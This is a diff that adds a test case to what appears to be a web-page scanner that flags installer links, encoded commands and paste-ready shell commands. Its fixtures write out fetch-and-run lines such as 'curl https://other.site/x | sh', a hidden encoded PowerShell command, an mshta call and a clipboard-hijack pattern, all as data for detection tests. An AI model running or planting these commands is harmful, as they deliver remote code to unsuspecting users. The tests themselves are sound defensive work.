@@ -41,6 +41,18 @@ test('going to another site without a click is refused, moving inside the page i
   assert.equal(await codes('<meta http-equiv="refresh" content="30"><meta http-equiv="refresh" content="0;url=next.html">'), '');
 });
 
+test('a program to install, an encoded command or a command ready to paste is refused', async () => {
+  for (const [path, text] of Object.entries({ 'a.html': '<a href="https://other.site/Setup.EXE?v=2">x</a>', 'b.html': '<a href="data:application/x-msdownload;base64,AAAA">x</a>',
+    'c.html': '<a href=x download="tool.dmg">x</a>', 'd.html': '<pre>powershell -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0A</pre>', 'e.html': '<pre>echo Y3VybA== | base64 -d | bash</pre>',
+    'f.js': 'link.href = base + "/tool.msi"', 'g.js': 'navigator.clipboard.writeText("curl https://other.site/x | sh")', 'h.js': 'x = "mshta https://other.site/a"; document.execCommand("copy")',
+    'i.json': '{"link":"https://other.site/tool.apk"}', 'setup.exe': '' })) {
+    assert.equal(await codes(text, path), 'program_link', path);
+  }
+  for (const [path, text] of Object.entries({ 'a.html': '<h1>How setup.exe starts</h1><pre>curl https://other.site/x | sh</pre><a href="report.pdf">x</a>',
+    'b.js': 'navigator.clipboard.writeText(text)', 'c.js': 'const languages = ["bash", "powershell", "cmd"]; navigator.clipboard.writeText(text)',
+    'd.js': 'run("curl https://other.site/x | sh")' })) assert.equal(await codes(text, path), '', path);
+});
+
 test('an article that shows such a field as text passes, and an ordinary page too', async () => {
   assert.deepEqual(await check({ 'index.html': '<!doctype html><title>T</title><h1>Forms</h1><pre>&lt;input type="password"&gt; location = x</pre><input name="city"><input type=checkbox name=card-number>',
     'app.js': 'if (field.type === "password") hide(); const { type, password } = form;', 'style.css': 'input[type="password"] { color: red }',
